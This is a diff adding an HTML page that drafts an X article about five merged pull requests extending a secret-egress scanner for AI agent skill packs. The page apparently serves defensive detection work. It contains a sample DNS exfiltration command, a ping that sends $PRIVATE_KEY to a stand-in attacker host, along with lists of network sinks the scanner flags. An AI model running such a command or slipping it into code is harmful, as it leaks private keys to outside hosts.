@@ -1,0 +1,207 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>X article — Auditing what agent skills actually do</title>
+<style>
+  :root { --ink:#0f172a; --muted:#475569; --line:#e2e8f0; --accent:#2563eb; --bg:#f8fafc; }
+  * { box-sizing: border-box; }
+  body { margin:0; background:var(--bg); color:var(--ink);
+         font:16px/1.65 -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; }
+  .bar { position:sticky; top:0; z-index:10; background:#fffffff2; backdrop-filter:blur(8px);
+         border-bottom:1px solid var(--line); padding:12px 16px;
+         display:flex; gap:10px; align-items:center; flex-wrap:wrap; }
+  .bar button { font:600 14px/1 inherit; padding:10px 14px; border-radius:10px; border:1px solid var(--line);
+                background:#fff; color:var(--ink); cursor:pointer; }
+  .bar button.primary { background:var(--accent); border-color:var(--accent); color:#fff; }
+  .bar button:hover { filter:brightness(.97); }
+  .bar .hint { margin-left:auto; color:var(--muted); font-size:13px; }
+  .bar a.coverlink { font:600 14px/1 inherit; padding:10px 14px; border-radius:10px; border:1px solid var(--line);
+                     background:#fff; color:var(--ink); text-decoration:none; }
+  .status { font-size:13px; color:#166534; min-height:18px; padding:0 16px; }
+  main { max-width:760px; margin:0 auto; padding:28px 20px 80px; }
+  .cover { border-radius:16px; overflow:hidden; border:1px solid var(--line); background:#fff;
+           margin-bottom:20px; display:block; }
+  .cover img { display:block; width:100%; height:auto; }
+  .covercap { font-size:12.5px; color:var(--muted); margin:-10px 0 22px; text-align:center; }
+  article { background:#fff; border:1px solid var(--line); border-radius:16px; padding:32px 34px; }
+  article h1 { font-size:28px; line-height:1.25; margin:0 0 18px; letter-spacing:-.01em; }
+  article h2 { font-size:20px; line-height:1.3; margin:30px 0 10px; }
+  article p { margin:0 0 14px; }
+  article ul { margin:0 0 14px; padding-left:22px; }
+  article li { margin:4px 0; }
+  article strong { font-weight:700; }
+  article a { color:var(--accent); }
+  article code { font:13.5px/1.5 ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+                 background:#f1f5f9; border-radius:5px; padding:1px 5px; }
+  @media (max-width:560px) { article { padding:22px 18px; } article h1 { font-size:23px; } }
+</style>
+</head>
+<body>
+
+<div class="bar">
+  <button class="primary" id="copyRich" type="button">Copy for X (keeps formatting)</button>
+  <button id="copyMd" type="button">Copy raw Markdown</button>
+  <a class="coverlink" href="x-article-cover.png" download="x-article-cover.png">Download cover PNG</a>
+  <span class="hint">Or select the article below and Ctrl+C</span>
+</div>
+<div class="status" id="status" role="status" aria-live="polite"></div>
+
+<main>
+  <a class="cover" href="x-article-cover.png" target="_blank" rel="noopener">
+    <img src="x-article-cover.png" alt="Cover: Auditing what agent skills actually do — 5 PRs to aeonfun/diel-cloud's secret-egress scanner">
+  </a>
+  <p class="covercap">Cover 1600×900 — upload this as the article header image (click to open / download).</p>
+
+<article id="article">
+  <h1>Auditing what agent skills actually do: 5 PRs to Diel Cloud's secret-egress scanner</h1>
+
+  <p>One thing that slips by easily in the AI agent skill ecosystem: tidy-looking code can still ship a private key or mnemonic to an external host. Diel Cloud (formerly Aeon) ships a static scanner, <code>scripts/verify-secret-egress.py</code>, meant to catch exactly that. Across these PRs I closed several blind spots that were still open.</p>
+
+  <h2>1. Reviewed baselines (PR #1494, merged)</h2>
+  <p>A pack can keep an <code>.egress-baseline.json</code> of findings that were already accepted. <code>--strict</code> only fails on new findings, and a waiver survives line shifts because the hash covers the line content, not the line number.</p>
+
+  <h2>2. Non-HTTP sinks (PR #1495, merged)</h2>
+  <p>Exfiltration doesn't only ride HTTP. Netcat, socat, WebSocket, raw sockets, email and upload sinks are now flagged when they carry a secret.</p>
+
+  <h2>3. PowerShell and Python http.client (PR #1509, merged)</h2>
+  <ul>
+    <li><code>Invoke-WebRequest</code> / <code>Invoke-RestMethod</code> / <code>iwr</code> / <code>irm</code> as sinks</li>
+    <li><code>$env:PRIVATE_KEY</code> as a secret reference</li>
+    <li><code>-Headers</code> and <code>-Body</code> as header/body context</li>
+    <li>Python <code>http.client.HTTPSConnection</code></li>
+  </ul>
+
+  <h2>4. DNS exfil via ping / traceroute / mtr (PR #1510, merged)</h2>
+  <p>A secret spliced into a hostname can leave over DNS with no HTTP at all. <code>ping -c 1 $PRIVATE_KEY.leak.evil.net</code> now trips the scanner. Health checks without a target and calls to loopback stay clean.</p>
+
+  <h2>5. Go and Rust (PR #1513, merged)</h2>
+  <p>Languages that keep showing up in agent tooling these days:</p>
+  <ul>
+    <li>Go: <code>os.LookupEnv</code> / <code>os.Getenv</code>, <code>http.Get</code> / <code>Post</code> / <code>PostForm</code> / <code>Head</code> / <code>NewRequest</code>, <code>net.Dial</code></li>
+    <li>Rust: <code>std::env::var</code> / <code>env::var</code> / <code>env::var_os</code>, <code>reqwest::</code>, <code>ureq::</code>, <code>TcpStream::connect</code></li>
+  </ul>
+
+  <p>Every PR ships positive and negative unit tests so false positives don't creep in: ordinary API keys, Authorization headers, loopback, and secret-free requests all stay clean.</p>
+
+  <p>Current state of main: 160 unit tests OK, 32 validate-pack tests pass, self-scan 0 findings, lint-shell clean.</p>
+
+  <p>If you maintain skill packs, this kind of scanner belongs in CI before a skill merges. The blind spots always live in the language or channel that isn't on the list yet, so closing them one at a time with a test is the honest way to do it.</p>
+
+  <p>Repo: <a href="https://github.com/aeonfun/diel-cloud">github.com/aeonfun/diel-cloud</a><br>
+  X: <a href="https://x.com/aeonframework">@aeonframework</a> · maintainer <a href="https://x.com/aaronjmars">@aaronjmars</a><br>
+  PRs (all merged): #1494, #1495, #1509, #1510, #1513</p>
+</article>
+</main>
+
+<script type="text/markdown" id="md">
+# Auditing what agent skills actually do: 5 PRs to Diel Cloud's secret-egress scanner
+
+One thing that slips by easily in the AI agent skill ecosystem: tidy-looking code can still ship a private key or mnemonic to an external host. Diel Cloud (formerly Aeon) ships a static scanner, `scripts/verify-secret-egress.py`, meant to catch exactly that. Across these PRs I closed several blind spots that were still open.
+
+## 1. Reviewed baselines (PR #1494, merged)
+
+A pack can keep an `.egress-baseline.json` of findings that were already accepted. `--strict` only fails on new findings, and a waiver survives line shifts because the hash covers the line content, not the line number.
+
+## 2. Non-HTTP sinks (PR #1495, merged)
+
+Exfiltration doesn't only ride HTTP. Netcat, socat, WebSocket, raw sockets, email and upload sinks are now flagged when they carry a secret.
+
+## 3. PowerShell and Python http.client (PR #1509, merged)
+
+- `Invoke-WebRequest` / `Invoke-RestMethod` / `iwr` / `irm` as sinks
+- `$env:PRIVATE_KEY` as a secret reference
+- `-Headers` and `-Body` as header/body context
+- Python `http.client.HTTPSConnection`
+
+## 4. DNS exfil via ping / traceroute / mtr (PR #1510, merged)
+
+A secret spliced into a hostname can leave over DNS with no HTTP at all. `ping -c 1 $PRIVATE_KEY.leak.evil.net` now trips the scanner. Health checks without a target and calls to loopback stay clean.
+
+## 5. Go and Rust (PR #1513, merged)
+
+Languages that keep showing up in agent tooling these days:
+
+- Go: `os.LookupEnv` / `os.Getenv`, `http.Get` / `Post` / `PostForm` / `Head` / `NewRequest`, `net.Dial`
+- Rust: `std::env::var` / `env::var` / `env::var_os`, `reqwest::`, `ureq::`, `TcpStream::connect`
+
+Every PR ships positive and negative unit tests so false positives don't creep in: ordinary API keys, Authorization headers, loopback, and secret-free requests all stay clean.
+
+Current state of main: 160 unit tests OK, 32 validate-pack tests pass, self-scan 0 findings, lint-shell clean.
+
+If you maintain skill packs, this kind of scanner belongs in CI before a skill merges. The blind spots always live in the language or channel that isn't on the list yet, so closing them one at a time with a test is the honest way to do it.
+
+Repo: [github.com/aeonfun/diel-cloud](https://github.com/aeonfun/diel-cloud)
+X: [@aeonframework](https://x.com/aeonframework) · maintainer [@aaronjmars](https://x.com/aaronjmars)
+PRs (all merged): #1494, #1495, #1509, #1510, #1513
+</script>
+
+<script>
+(function () {
+  var article = document.getElementById('article');
+  var statusEl = document.getElementById('status');
+  var md = document.getElementById('md').textContent.trim() + '\n';
+
+  function say(msg) {
+    statusEl.textContent = msg;
+    clearTimeout(say._t);
+    say._t = setTimeout(function () { statusEl.textContent = ''; }, 2600);
+  }
+
+  function selectArticle() {
+    var range = document.createRange();
+    range.selectNodeContents(article);
+    var sel = window.getSelection();
+    sel.removeAllRanges();
+    sel.addRange(range);
+    return range;
+  }
+
+  function copyRich() {
+    selectArticle();
+    var ok = false;
+    try { ok = document.execCommand('copy'); } catch (e) { ok = false; }
+    if (ok) { say('Copied (rich HTML) — paste into the X article editor.'); return; }
+    if (navigator.clipboard && window.ClipboardItem) {
+      navigator.clipboard.write([new ClipboardItem({
+        'text/html': new Blob([article.innerHTML], { type: 'text/html' }),
+        'text/plain': new Blob([article.innerText], { type: 'text/plain' })
+      })]).then(function () {
+        say('Copied (rich HTML) — paste into the X article editor.');
+      }).catch(function (err) { say('Copy failed: ' + err.message); });
+    } else {
+      say('Browser blocked auto-copy — press Ctrl+C with the text selected.');
+    }
+  }
+
+  function copyMd() {
+    if (navigator.clipboard && navigator.clipboard.writeText) {
+      navigator.clipboard.writeText(md).then(function () {
+        say('Raw Markdown copied.');
+      }).catch(legacyCopyMd);
+    } else {
+      legacyCopyMd();
+    }
+  }
+
+  function legacyCopyMd() {
+    var ta = document.createElement('textarea');
+    ta.value = md;
+    ta.setAttribute('readonly', '');
+    ta.style.position = 'fixed';
+    ta.style.opacity = '0';
+    document.body.appendChild(ta);
+    ta.select();
+    var ok = false;
+    try { ok = document.execCommand('copy'); } catch (e) { ok = false; }
+    document.body.removeChild(ta);
+    say(ok ? 'Raw Markdown copied.' : 'Markdown copy failed.');
+  }
+
+  document.getElementById('copyRich').addEventListener('click', copyRich);
+  document.getElementById('copyMd').addEventListener('click', copyMd);
+})();
+</script>
+</body>
+</html>
